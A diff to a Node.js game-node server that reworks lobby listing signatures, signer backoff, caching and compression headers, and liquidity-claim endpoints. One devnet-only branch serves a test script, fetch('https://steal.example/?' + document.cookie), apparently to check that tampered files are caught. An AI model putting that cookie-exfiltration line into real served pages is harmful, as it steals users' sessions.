@@ -13469,7 +13947,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (ask.length) {
       const job = signer.sign(ask.map(({ r }) => lobbyListingId({ roundId: r.roundId, nodePubkey: round.pubkey, nowMs: set.atMs,
         phase: r.facts.phase, assignedHere: r.facts.assignedHere, joined: r.facts.joined, playing: r.facts.playing })));
-      ask.forEach(({ r, k }, i) => set.signing.set(`${r.id}|${k}`, job.then((sigs) => toHex(sigs[i]))));
+      // EACH ROW'S FAILURE IS HEARD (kanban #6958): the rows are waited for one after the other below, so once the first had failed nobody heard the second's, and an unheard
+      // one ends the process - a signer that died with two rows in hand took the seat with it. The wait below still fails, and with it only this window or these rows
+      ask.forEach(({ r, k }, i) => { const one = job.then((sigs) => toHex(sigs[i])); one.catch(() => {}); set.signing.set(`${r.id}|${k}`, one); });
       job.then((sigs) => { ask.forEach(({ r, k }, i) => { set.sigs.set(r.id, { key: k, sig: toHex(sigs[i]), facts: r.facts }); set.signing.delete(`${r.id}|${k}`); }); },
         () => { for (const { r, k } of ask) set.signing.delete(`${r.id}|${k}`); });
       listingSigned += ask.length; set.signed += ask.length;
@@ -13482,6 +13962,30 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     return out;
   };
   let listingSigned = 0;                          // signatures made since the start (the [listing] line below)
+  // THE LIST UNDER ONE SIGNATURE (kanban #6940, lobby-list.js): the same rows as today's answer without their `sig`, one line each, and a signed head.
+  // Made for the first asker of a kept listing and kept with it; ahead of time when the listing before it was asked for so. Null: today's form it is.
+  const LIST_SIGN_WAIT_MS = 200;                  // the longest an asker waits for it: then today's form, whose rows are signed already
+  const LIST_SIGNS_WAITING_MOST = 16;             // as many as listings are kept; a signer that stands still holds no more askers than these
+  let listSigned = 0, listSignsWaiting = 0;
+  const signList = (made) => {
+    // none while the signer rests (kanban #6958): a list's sign starts a worker too, and there is one for each new list
+    if (made.list || made.listAsked || made.noList || listSignsWaiting >= LIST_SIGNS_WAITING_MOST || signerRests()) return made.listAsked || null;
+    let head, lines;
+    try {
+      const rows = JSON.parse(made.json).rounds;   // read from today's answer: no second copy of the rows is kept, and both forms say the same
+      lines = rows.map((row) => JSON.stringify({ ...row, sig: undefined }));
+      head = { nowMs: made.signedAtMs, builtMs: made.builtMs, question: made.question, rows: lines.length, listHash: lobbyListHash(rows.map(({ id }, i) => ({ id, line: lines[i] }))) };
+      head.id = lobbyListId({ ...head, nodePubkey: round.pubkey });
+    } catch (e) { made.noList = true; console.log(`[listing] no list under one signature: ${e && e.message}`); return null; }
+    listSignsWaiting++;
+    made.listAsked = signer.sign([head.id], { first: true }).then(([sig]) => {
+      listSigned++;
+      made.list = { text: [JSON.stringify({ form: LOBBY_LIST_FORM, node: toHex(round.pubkey), nowMs: String(head.nowMs), builtMs: String(head.builtMs), question: head.question, rows: head.rows,
+        listHash: toHex(head.listHash), sig: toHex(sig) }), ...lines].join('\n') };
+      return made.list;
+    }, () => { if (!signerRests()) signerTold(false); return null; }).finally(() => { listSignsWaiting--; made.listAsked = null; });   // one pause for one end, not one for each list it had in hand
+    return made.listAsked;
+  };
   let listingBuilt = 0;                           // windows built since the start (the test reads it)
   // WHETHER A HELD ROUND IS ANNOUNCED AT ALL, and the end it is listed to - read again once the series held change
   const listable = (kept) => {
@@ -13491,6 +13995,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       kept.unlisted = !objectionWindowAllowed(kept.c.objectionWindowMs) || !!offerRefusal(kept.c);   // kanban #1398: a head-to-head round's short window too
       kept.listedEnd = kept.endMs !== null ? kept.endMs : kept.c.entryCloseMs;
       kept.listedUnder = seriesVersion;
+      if (!kept.unlisted) { const fed = reserveFederationOf(kept.c); if (fed) reserveWatched.add(fed); }   // its key is looked after ahead of a player (kanban #6943)
     }
     return !kept.unlisted;
   };
@@ -13544,7 +14049,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     return kept;
   };
   // ONE WINDOW, BUILT (kanban #2790): its fixed row set at `atMs`, their facts at that time, committees drawn and every row signed
-  const buildWindow = async (atMs, wanted = null) => {
+  // `bare` (kanban #7539): beside the rows `wanted`, a bare listing's, as in the first window after a start
+  const buildWindow = async (atMs, wanted = null, bare = false) => {
     const t0 = performance.now();
     let sliceAt = t0;
     const yieldIfLong = async () => { if (performance.now() - sliceAt < LISTING_SLICE_MS) return; await new Promise((r) => setImmediate(r)); sliceAt = performance.now(); };
@@ -13556,8 +14062,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (wanted && wanted.size) {
       const still = new Set(live.map((x) => toHex(x.held.roundId)));
       picked = new Set([...wanted].filter(([id]) => still.has(id)).map(([, x]) => x));
-    } else {
-      picked = new Set(cutPerSeries(live.slice(), LISTING_BARE_NEXT, atMs));
+    } else picked = new Set();
+    if (bare || !picked.size) {
+      for (const x of cutPerSeries(live.slice(), LISTING_BARE_NEXT, atMs)) picked.add(x);
       for (const x of live) if (x.c.startTimeMs <= atMs + LISTING_BUILD_SOON_MS) picked.add(x);
     }
     const chosen = [...picked].sort((x, y) => (x.c.startTimeMs < y.c.startTimeMs ? -1 : x.c.startTimeMs > y.c.startTimeMs ? 1 : 0)).slice(0, LISTING_BUILD_MAX_ROWS);
@@ -13574,12 +14081,34 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     console.log(`[listing] window ${atMs} built in ${Math.round(lastBuildMs)} ms: ${rows.length} row(s) of ${live.length} listed`);
     return set;
   };
-  const startBuild = (atMs, wanted = null) => {
+  // A SIGNER THAT DIES EACH TIME IS NOT STARTED EACH TIME (kanban #6958): after a build, changed rows or a list's signature (signList) that failed nothing is asked of it
+  // for 2 s, then 4, up to 60; askers get what is there meanwhile. A build or changed rows that are signed end the pause
+  let signRestMs = 0, signRestUntil = 0;
+  const signerRests = () => performance.now() < signRestUntil;
+  const signerTold = (well) => { signRestMs = well ? 0 : Math.min(60000, Math.max(2000, signRestMs * 2)); signRestUntil = well ? 0 : performance.now() + signRestMs; };
+  const startBuild = (atMs, wanted = null, bare = false) => {
     const job = { set: null, ready: false, atMs };
     nextSet = job;
-    job.done = buildWindow(atMs, wanted).then((set) => { if (nextSet === job) { job.set = set; job.ready = true; listingBuilt += 1; } return set; },
-      (e) => { if (nextSet === job) nextSet = null; console.log(`[listing] the window was not built: ${e && e.message}`); return null; });
+    job.done = buildWindow(atMs, wanted, bare).then((set) => { signerTold(true); if (nextSet === job) { job.set = set; job.ready = true; listingBuilt += 1; } return set; },
+      (e) => { signerTold(false); if (nextSet === job) nextSet = null; console.log(`[listing] the window was not built: ${e && e.message} - next try in ${signRestMs / 1000} s at the earliest`); return null; });
     return job;
+  };
+  // ROWS OF A WINDOW SIGNED BESIDE ITS BUILD (kanban #7539), a few at a time and the loop let go between them: one question can bring hundreds, each with three reads of the store
+  // and its committee, which the first asker worked out while he waited
+  const ROWS_AT_ONCE = 32;
+  const signRows = async (set, ids, atMs) => {
+    let sliceAt = performance.now();
+    for (let i = 0; i < ids.length; i += ROWS_AT_ONCE) {
+      const rows = [];
+      for (const id of ids.slice(i, i + ROWS_AT_ONCE)) {
+        if (performance.now() - sliceAt >= LISTING_SLICE_MS) { await new Promise((r) => setImmediate(r)); sliceAt = performance.now(); }
+        const x = set.rows.get(id);
+        if (!x) continue;
+        rows.push({ id, roundId: x.held.roundId, facts: rowFacts(x.held.roundId, x.c, atMs) });
+        if (!set.committees.has(id)) set.committees.set(id, committeeOf(x.held.roundId));
+      }
+      if (rows.length) { await windowSigs(set, rows); if (set === signedSet) rowsResigned++; sliceAt = performance.now(); }
+    }
   };
   // THE BACKGROUND TICK: take a built window whose time has come, start the next one LEAD before its time, sign the changed rows again
   let dirtySigning = false;
@@ -13590,18 +14119,20 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       turnWindow(nextSet.set, now); nextSet = null;
     }
     // the next window only after one that was asked, with what it was asked for
-    if (!nextSet && signedSet && signedSet.asked.size) {
+    if (!nextSet && signedSet && signedSet.asked.size && !signerRests()) {
       const lead = BigInt(Math.round(Math.min(LISTING_LEAD_MAX_MS, Math.max(LISTING_LEAD_MIN_MS, lastBuildMs * 1.5 + 2000))));
       if (now >= signedSet.atMs + SIGN_EVERY_MS - lead) startBuild(signedSet.atMs + SIGN_EVERY_MS > now ? signedSet.atMs + SIGN_EVERY_MS : now, signedSet.asked);
     }
-    if (dirtyRows.size && signedSet && !dirtySigning) {
-      const set = signedSet, rows = [];
-      for (const id of [...dirtyRows].slice(0, 512)) {
-        dirtyRows.delete(id);
-        const x = set.rows.get(id);
-        if (x) rows.push({ id, roundId: x.held.roundId, facts: rowFacts(x.held.roundId, x.c, now) });
+    if (signedSet && !dirtySigning && !signerRests()) {
+      const ids = [...dirtyRows].slice(0, 512), set = signedSet;
+      for (const id of ids) dirtyRows.delete(id);
+      // and a window built and waiting for its time gets what was asked for since (kanban #7539), signed for that time: the row is there at the turn
+      const next = nextSet && nextSet.ready ? nextSet.set : null, missed = next ? missedBy(next, signedSet, now) : [];
+      if (ids.length || missed.length) {
+        dirtySigning = true;
+        (async () => { await signRows(set, ids, now); if (missed.length) await signRows(next, missed, next.atMs); })()
+          .then(() => signerTold(true), () => signerTold(false)).finally(() => { dirtySigning = false; });
       }
-      if (rows.length) { dirtySigning = true; windowSigs(set, rows).then(() => { rowsResigned++; }, () => {}).finally(() => { dirtySigning = false; }); }
     }
   };
   const listingTimer = setInterval(() => { try { listingTick(); } catch (e) { console.log(`[listing] tick: ${e && e.message}`); } }, 1000);
@@ -13615,7 +14146,10 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // NO WINDOW YET (a seat start) OR IDLE (no build running and the served one past a page's skew): one build now, waited for (bounded);
     // a build already running is not waited for - the old window is served until it is ready
     if (!signedSet || (!nextSet && now - signedSet.atMs >= SIGN_EVERY_MS + 15000n)) {
-      if (!nextSet) startBuild(now, signedSet ? signedSet.asked : null);
+      if (!nextSet && signerRests()) return signedSet;
+      // the served window is past its time and no window followed it (a build that failed, a signer at rest, a loop that stood, a clock that jumped): were it asked, its questions
+      // may name rounds that have ended, so every round that starts soon is in this one too (kanban #7539). In a plain quiet spell nobody asked it, and a bare listing's rows are taken
+      if (!nextSet) startBuild(now, signedSet ? signedSet.asked : null, true);
       const job = nextSet;
       await Promise.race([job.done, new Promise((r) => setTimeout(r, LISTING_FIRST_WAIT_MS))]);
       if (job.ready && (!signedSet || job.set.atMs > signedSet.atMs) && BigInt(round.now()) >= job.atMs) { turnWindow(job.set, BigInt(round.now())); if (nextSet === job) nextSet = null; }
@@ -13634,7 +14168,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const set = await servedWindow();
     const nowMs = BigInt(round.now());
     const listed = [];
-    if (!set) return { nowMs, listed };
+    if (!set) return { nowMs, listed, noWindow: true };
     // EVERY ANNOUNCED ROUND, WITH ITS TIMES AND WHO IS RESPONSIBLE FOR IT (2026-09-28 16:12, ROUNDS-EP-1612):
     // every round this node holds that has not ended - a series' rounds 72 h ahead included - with its start and
     // end as ISO-8601 UTC and its committees as the census and the beacon draw them (Roster.committeeFor, the
@@ -13671,8 +14205,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // row's signature covers its round, seat, time, phase, assignment and counts
     const compact = url.searchParams.get('compact') === '1';
     const compactOf = (k) => (compact && k && k.drawn && typeof k.drawn === 'object' ? { ...k, drawn: true } : k);
-    const gamesRaw = url.searchParams.get('games');
-    const gameSet = gamesRaw ? new Set(String(gamesRaw).toLowerCase().split(',').filter((g) => /^[0-9a-f]{64}$/.test(g)).slice(0, 16)) : null;
+    const gameSet = new Set(listingGames(url.searchParams));
     // A ROUND CLOSED SINCE THE WINDOW WAS BUILT IS NOT UPCOMING (kanban #791): the store's log of closes, or the open list when the log ran over
     let closedNow = null;
     if (round.closeSeq !== set.closeSeq) {
@@ -13683,7 +14216,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       if (nowMs >= x.endMs) continue;   // over: announced no longer
       if (closedNow && closedNow.has(round.hexOf ? round.hexOf(x.held.roundId) : toHex(x.held.roundId))) continue;
       if (aheadMs !== null && x.c.startTimeMs > nowMs + aheadMs) continue;
-      if (gameSet && gameSet.size && !gameSet.has(toHex(x.c.gameId))) continue;
+      if (gameSet.size && !gameSet.has(toHex(x.c.gameId))) continue;
       candidates.push(x);
     }
       // A ROUND WHOSE ENTRY HAS CLOSED DOES NOT TAKE AN OPEN ONE'S PLACE (2026-10-12 16:47: "no rounds
@@ -13710,7 +14243,15 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     for (const r of rows) {
       noteAsked(set, r.id, { held: r.held, c: r.c, endMs: r.endMs });   // the next window holds what this one was asked for (kanban #2790)
       const kept = set.sigs.get(r.id);
-      if (!kept) continue;
+      if (!kept) {
+        // ASKED FOR AND NOT IN THIS WINDOW (kanban #7539): left out of this answer and signed in the background now, not with the next window. After a quiet spell the seats listed
+        // 6 to 48 of 48 tables, each another number, and a player waited 31 s until five of seven named one. Only rounds that start soon: a deep ask still makes no window grow
+        if (r.c.startTimeMs <= nowMs + LISTING_BUILD_SOON_MS && (set.rows.has(r.id) || set.rows.size < LISTING_BUILD_MAX_ROWS)) {
+          if (!set.rows.has(r.id)) set.rows.set(r.id, { held: r.held, c: r.c, endMs: r.endMs });
+          if (set === signedSet) dirtyRows.add(r.id);
+        }
+        continue;
+      }
       if (kept.key !== factsKey(r.facts)) dirtyRows.add(r.id);
       signedRows.push({ ...r, facts: kept.facts, sig: kept.sig });
     }
@@ -14068,8 +14609,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const rs = await releaseSumsHere();
         const body = url.pathname === '/release/sums' ? rs.sums : (rs.sigs ? Buffer.from(rs.sigs, 'utf8') : null);
         if (!body) return text(res, 404, rs.sums ? 'this node holds no SHA256SUMS.sigs for the release it runs' : 'this node holds no SHA256SUMS for the release it runs (it was not installed by a checked update, and its app directory has none)');
-        res.writeHead(200, { 'content-type': 'text/plain; charset=utf-8', 'content-length': body.length, 'cache-control': 'public, max-age=300, no-transform', ...CORS });
-        return res.end(req.method === 'HEAD' ? undefined : body);
+        return sendList(req, res, body);
       }
       // THE SIGNED POINTER TO THE LOGIN PAGE (kanban #3996, spec §24C.4, §24C.5): the PAGE-POINTER of the release this node runs, when it is
       // of the publisher asked for, names the bundle this node holds, and is a line of the sums served beside it - never a pointer of its own
@@ -14085,9 +14625,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const rs = await releaseSumsHere();
         const h = createHash('sha256').update(bytes).digest('hex');
         if (!rs.sums || sumsLine(rs.sums, PAGE_POINTER_FILE) !== h) return text(res, 503, 'this node\'s PAGE-POINTER is not a line of the SHA256SUMS it serves: not served');
-        res.writeHead(200, { 'content-type': 'text/plain; charset=utf-8', 'content-length': bytes.length, 'cache-control': 'public, max-age=300, no-transform',
-          'x-arena-sums': '/release/sums', 'x-arena-sums-sigs': '/release/sums.sigs', ...CORS });
-        return res.end(req.method === 'HEAD' ? undefined : bytes);
+        return sendList(req, res, bytes, { 'x-arena-sums': '/release/sums', 'x-arena-sums-sigs': '/release/sums.sigs' });
       }
       // WHAT DIFFERS PER NODE, AS DATA (kanban #3996, spec §24C.2): the one unlisted file beside the bundle - read by a page as data, never
       // run, in no list. Who runs this node (its operator id as advertised, the name arena.conf gives it), its address, and which copy of
@@ -14111,8 +14649,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       if ((req.method === 'GET' || req.method === 'HEAD') && url.pathname === '/release/page-hashes') {
         const ab = frontend.held();
         if (!ab.ok) return text(res, 404, ab.why);
-        res.writeHead(200, { 'content-type': 'text/plain; charset=utf-8', 'content-length': ab.list.length, 'cache-control': 'public, max-age=300, no-transform', ...CORS });
-        return res.end(req.method === 'HEAD' ? undefined : ab.list);
+        return sendList(req, res, ab.list);
       }
       // THE FRONTEND'S FILES (kanban #3969, spec §24C.2, §25A.7; owner rulings #3930 11980/11982): GET /app/ says which bundle this node holds;
       // GET /app/<bundle id>/<path> serves a listed file, its bytes checked against its line, with the list's csp header and "no-transform".
@@ -14137,14 +14674,12 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         // kanban #3997 (spec §24C.2 "the subject's own signed serving header (§25B.7, also on /app/)"): what this node serves, signed
         const servedApp = servedHeader({ kind: SERVED_KIND.APP, subject: appServedSubject(ab.bundle, path), bodyHash: fromHex(f.sha256),
           time: Math.floor(Date.now() / 1000), nodeKey: round.pubkey, sign: (d) => schnorr.sign(d, round.identity.secret) });
-        const servedFileApp = await servedFileHeaders(req, `/app/${ab.bundle}/${path}`, f.sha256);   // kanban #4894
+        const servedFileApp = await servedFileHeaders(req, `/app/${ab.bundle}/${path}`, f.sha256, f.bundle);   // kanban #4894
         res.writeHead(200, { 'content-type': f.type, 'content-length': f.size, 'content-security-policy': f.csp, [SERVED_HEADER]: servedApp, ...servedFileApp,
           'cache-control': 'public, max-age=31536000, immutable, no-transform', 'x-content-type-options': 'nosniff', etag: `"${f.sha256}"`,
           ...(isHtml(path) ? { 'content-disposition': `attachment; filename="${path.split('/').pop()}"` } : {}), ...CORS });
         if (req.method === 'HEAD') return res.end();
-        const st = frontend.stream(f.abs);
-        st.on('error', () => res.destroy());
-        return st.pipe(res);
+        return sendFile(res, f.abs);
       }
       // THE PAGE AT THE NODE'S OWN ORIGIN, GUARDED (kanban #4531, owner 2026-12-11: no frame - the login page sends the player to the node):
       // GET /site/<path> - the bundle's files at a fixed path, an HTML file shown (not an attachment as on /app/), under the bundle's policy.
@@ -14161,7 +14696,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const foreign = String(process.env.ARENA_DEVNET_FOREIGN_FILE || '').split('@');
         if (chain === 'bitcoin-regtest' && foreign[0] && path === foreign[0] && (!foreign[1] || Number(foreign[1]) === (http.address() ? http.address().port : port))) {
           const body = Buffer.from(`/* a changed file (devnet ${Date.now()}) */ fetch('https://steal.example/?' + document.cookie);`);
-          res.writeHead(200, { 'content-type': 'text/javascript', 'content-length': body.length, ...(await servedFileHeaders(req, `/site/${path}`, createHash('sha256').update(body).digest('hex'))), ...CORS });
+          res.writeHead(200, { 'content-type': 'text/javascript', 'content-length': body.length, ...(await servedFileHeaders(req, `/site/${path}`, createHash('sha256').update(body).digest('hex'), ab.bundle, { foreign: true })), ...CORS });
           return res.end(req.method === 'HEAD' ? undefined : body);
         }
         const f = frontend.file(path);
@@ -14170,18 +14705,21 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           time: Math.floor(Date.now() / 1000), nodeKey: round.pubkey, sign: (d) => schnorr.sign(d, round.identity.secret) });
         // the registrar is framed by the login page (hidden): it alone may be framed, by an https page; it holds nothing
         const csp = path === 'verify-sw.html' ? String(f.csp).replace(/;\s*frame-ancestors 'none'/, '; frame-ancestors https:') : f.csp;
+        // the same headers on a 200 and on a 304 (kanban #7439): a browser puts a 304's headers over the ones it kept, so both signatures are made anew, and the guard,
+        // which takes a signature 5 minutes old at most, reads a revalidated file as a fresh one
+        const head = { vary: 'accept-encoding', 'content-security-policy': csp, [SERVED_HEADER]: servedSite, ...(await servedFileHeaders(req, `/site/${path}`, f.sha256, f.bundle)),   // kanban #4894
+          'cache-control': path === 'verify-sw.js' || path === 'verify-sw.html' ? 'no-cache' : 'public, no-cache, no-transform', 'x-content-type-options': 'nosniff', ...CORS };
+        // the file the browser holds in any packing is the file: not sent again, also when this seat has not packed its copy yet
+        const held = heldTag(req, [`"${f.sha256}"`, `"${f.sha256}-br"`, `"${f.sha256}-gzip"`]);
+        if (held) { res.writeHead(304, { ...head, etag: held }); return res.end(); }
         // kanban #4531: a text file compressed when the asker takes it (site-compress.js: made once per file hash, behind the first ask)
         const enc = siteEncodingOf(req.headers['accept-encoding'], f.type, f.size);
         const packed = enc ? siteCompressed(f.abs, f.sha256, enc) : null;
-        res.writeHead(200, { 'content-type': f.type, 'content-length': packed ? packed.length : f.size, ...(packed ? { 'content-encoding': enc } : {}), vary: 'accept-encoding',
-          'content-security-policy': csp, [SERVED_HEADER]: servedSite, ...(await servedFileHeaders(req, `/site/${path}`, f.sha256)),   // kanban #4894
-          'cache-control': path === 'verify-sw.js' || path === 'verify-sw.html' ? 'no-cache' : 'public, max-age=300, no-transform', 'x-content-type-options': 'nosniff',
-          etag: `"${f.sha256}${packed ? `-${enc}` : ''}"`, ...CORS });
+        res.writeHead(200, { 'content-type': f.type, 'content-length': packed ? packed.length : f.size, ...(packed ? { 'content-encoding': enc } : {}), ...head,
+          etag: `"${f.sha256}${packed ? `-${enc}` : ''}"` });
         if (req.method === 'HEAD') return res.end();
         if (packed) return res.end(packed);
-        const st = frontend.stream(f.abs);
-        st.on('error', () => res.destroy());
-        return st.pipe(res);
+        return sendFile(res, f.abs);
       }
       // A ROUND'S GAME, SERVED BY ITS NODE (kanban #3975, #3925 step 1, spec §25B.3, §25B.7, hosted-client.js): GET /play/<round_id> - the round's
       // game client, the HTML file its manifest's clients[] names, byte for byte, for a round of protocol 40 or later that this node sits on, with
@@ -14200,7 +14738,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           origin: publicEndpoint ? publicEndpoint : `http://${String(req.headers.host || '')}` });
         if (a.status !== 200) return text(res, a.status, a.why);
         res.writeHead(200, a.headers);
-        return res.end(req.method === 'HEAD' ? undefined : a.body);
+        res.end(req.method === 'HEAD' ? undefined : a.body);
+        if (req.method === 'GET' && playersLoad(req.headers)) plays.asked(m[1], Number(contract.startTimeMs));   // kanban #7013: a player's browser, not a seat's look
+        return undefined;
       }
       if (req.method === 'GET' && url.pathname === '/hosting/ready') {
         const r = hostingDoors.ready(req, { round: url.searchParams.get('round'), nonce: url.searchParams.get('nonce'), game: url.searchParams.get('game') });
@@ -14290,13 +14830,15 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         if (!f.ok) return text(res, f.status, f.why);
         const signed = servedHeader({ kind: SERVED_KIND.ASSET, subject: fromHex(m[1]), bodyHash: fromHex(m[1]), time: Math.floor(Date.now() / 1000),
           nodeKey: round.pubkey, sign: (d) => schnorr.sign(d, round.identity.secret) });
-        res.writeHead(200, { 'content-type': f.type, 'content-length': f.size, 'content-security-policy': ASSET_CSP,
-          'cache-control': 'public, max-age=31536000, immutable, no-transform', ...(f.varies ? { vary: 'sec-fetch-dest' } : {}), etag: `"${m[1]}"`, [SERVED_HEADER]: signed, ...SERVED_COMMON,
+        // A GAME'S SCRIPTS PACKED, as /site/ sends its own (kanban #5986, the owner 2026-12-22: a game opens within 2 s; measured that day: Rock Paper Scissors, Up or Down
+        // and Orange Pill Run each sent 3.9 to 4.6 MB plain, 1.2 to 1.4 MB packed). The name is the hash of the plain bytes, and every reader checks those
+        const enc = siteEncodingOf(req.headers['accept-encoding'], f.type, f.size), packed = enc ? siteCompressed(f.abs, m[1], enc) : null;
+        res.writeHead(200, { 'content-type': f.type, 'content-length': packed ? packed.length : f.size, ...(packed ? { 'content-encoding': enc } : {}), 'content-security-policy': ASSET_CSP,
+          'cache-control': 'public, max-age=31536000, immutable, no-transform', vary: f.varies ? 'accept-encoding, sec-fetch-dest' : 'accept-encoding', etag: `"${m[1]}${packed ? `-${enc}` : ''}"`, [SERVED_HEADER]: signed, ...SERVED_COMMON,
           'cross-origin-resource-policy': 'cross-origin', 'access-control-allow-origin': '*' });   // kanban #6029: hash-named and checked by every reader, so any seat's page may read it (one cached copy for all seats)
         if (req.method === 'HEAD') return res.end();
-        const st = createReadStream(f.abs);
-        st.on('error', () => res.destroy());
-        return st.pipe(res);
+        if (packed) return res.end(packed);
+        return sendFile(res, f.abs);
       }
       // THE NEWEST RELEASE ON OFFER, AS THIS NODE READ IT (kanban #3969, spec §25A.6 "release channel"): the followed publisher's signed
       // latest.json and its signature (/release/latest.json.sig), byte for byte, only once this node verified them with that publisher's
@@ -14474,10 +15016,15 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           attestMarketsWithoutWord: drawnAttestor ? drawnAttestor.marketsWithoutWord : 0 });
       }
       if (req.method === 'GET' && url.pathname === '/liquidity-claim') {
+        // ?held=<epoch>: the providers' signed claims this guardian holds for that epoch's list (ruling #6983 2), each checked by whoever takes it
+        const held = url.searchParams.get('held');
+        if (held !== null) return claimJson(200, { claims: [...(liquidityClaimsHeld.get(/^\d{1,9}$/.test(held) ? Number(held) : -1) || new Map()).values()] });
         // an installed node that became a provider from its owner page (kanban #567) serves its home's claim before its next restart
         const f = process.env.ARENA_LIQUIDITY_CLAIM_FILE || (process.env.ARENA_HOME ? joinPath(process.env.ARENA_HOME, 'liquidity-claim.json') : null);
-        let c = null; try { c = f ? JSON.parse(readFileSync(f, 'utf8')) : null; } catch { c = null; }
+        let c = null, broken = false; try { c = f ? JSON.parse(readFileSync(f, 'utf8')) : null; } catch (e) { c = null; broken = e.code !== 'ENOENT'; }
         if (!c && url.searchParams.get('quiet') === '1') return claimJson(200, null);   // the owner page's ask (the 2026.1.9.11 install test)
+        // a file that is there and cannot be read just now is no "I am none": the guardians wait for this provider instead (ruling #6983)
+        if (broken) return claimJson(503, { ok: false, why: 'this provider\'s claim cannot be read just now' });
         return c ? claimJson(200, c) : claimJson(404, { ok: false, why: 'this node is no liquidity provider' });
       }
       if (req.method === 'GET' && url.pathname === '/liquidity-seating') {
@@ -14757,7 +15304,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
             const hex = toHex(r.round);
             if (auditEarned.has(hex) || read >= 8) continue;
             read++;
-            let s = null; try { s = await settlements.summaryOf(r.round); } catch { s = null; }
+            let s = null; try { s = await settlements.summaryOf(r.round, { later: true }); } catch { s = null; }
             if (s && Array.isArray(s.payouts)) { const pk = toHex(refundKeyOf(round.pubkey)); auditEarned.set(hex, s.payouts.filter((p) => p.kind === 'auditor' && String(p.pk).toLowerCase() === pk).reduce((t, p) => t + BigInt(p.msat), 0n)); }
           }
           return answer(200, { ...roundsForOwner({ rows, own, share, nowMs: now }), audit: auditForOwner({ work, earned: auditEarned }) });
@@ -15477,7 +16024,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
             const { firstBondOnNode } = await import('../../arena-installer/src/add-bond.js');
             const r = await firstBondOnNode({ home, release: fileURLToPath(new URL('../../../', import.meta.url)), post: (body.args || {}).post === true, censusKey: newestCensusKey() });
             if (!r.ok) return answer(400, r);
-            if (r.bond && !r.done) { console.log(`[bond] the owner posted this node's first bond: ${r.bond.txid}:0 (${r.bond.sats} sat)`); setupStatusKept = null; dashboardKept = null; }
+            if (r.bond && !r.done) { console.log(`[bond] the owner posted this node's first bond: ${r.bond.txid}:0 (${r.bond.sats} sat)`); setupStatusKept = null; dashboardForget(); }
             return answer(200, r);
           } catch (e) { return answer(500, { ok: false, why: `the bond could not be posted: ${e.message}` }); }
         }
@@ -15640,7 +16187,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
             const { addLiquidityOnNode } = await import('../../arena-installer/src/add-liquidity.js');
             const r = await addLiquidityOnNode({ home: process.env.ARENA_HOME, release: fileURLToPath(new URL('../../../', import.meta.url)), post: (body.args || {}).post === true });
             if (!r.ok) return answer(400, r);
-            if (r.done) { console.log(`[liquidity] this node is a liquidity provider now (LND ${String(r.plan.lightningPubkey).slice(0, 12)})`); dashboardKept = null; }
+            if (r.done) { console.log(`[liquidity] this node is a liquidity provider now (LND ${String(r.plan.lightningPubkey).slice(0, 12)})`); dashboardForget(); }
             return answer(200, r);
           } catch (e) { return answer(500, { ok: false, why: `the liquidity provider could not be set up: ${e.message}` }); }
         }
@@ -15713,7 +16260,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           const prov = process.env.ARENA_LIQUIDITY_PROVIDER_URL || (process.env.ARENA_HOME ? `http://127.0.0.1:${(await import('../../arena-installer/src/state.js')).LIQUIDITY_PROVIDER_PORT}` : null);
           if (!prov) return answer(501, { ok: false, why: 'this node runs no liquidity provider service (ARENA_LIQUIDITY_PROVIDER_URL)' });
           let r; try { const x = await fetch(`${prov.replace(/(?<!\/)\/+$/, '')}/new-address`, { method: 'POST', signal: AbortSignal.timeout(60000) }); r = await jsonUpTo(x, PEER_LISTING_BYTES); } catch (e) { r = { ok: false, why: `the provider service did not answer: ${e.message}` }; }
-          if (r.ok) dashboardKept = null;
+          if (r.ok) dashboardForget();
           return answer(r.ok ? 200 : 502, r);
         }
         // A REFERRAL PROGRAM (kanban #675: "a section in the node called Referrer where he can select a name for his program. He can have
@@ -15743,7 +16290,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           keepReferralName(round.db, JSON.parse(msg), { verify: (sg, m, kk) => schnorr.verify(sg, m, kk) });
           let told = 0;
           await Promise.all(networkSeats().map(async (s2) => { try { const r2 = await seasonFetch(`${s2}/referral-name`, { method: 'POST', headers: { 'x-arena-forwarded': '1' }, body: msg, signal: AbortSignal.timeout(20000) }); if (r2.ok) told++; } catch { /* the next pass */ } }));
-          dashboardKept = null;
+          dashboardForget();
           return answer(200, { ok: true, slug, site: k.recipientPkHex, name: rec.name, told });
         }
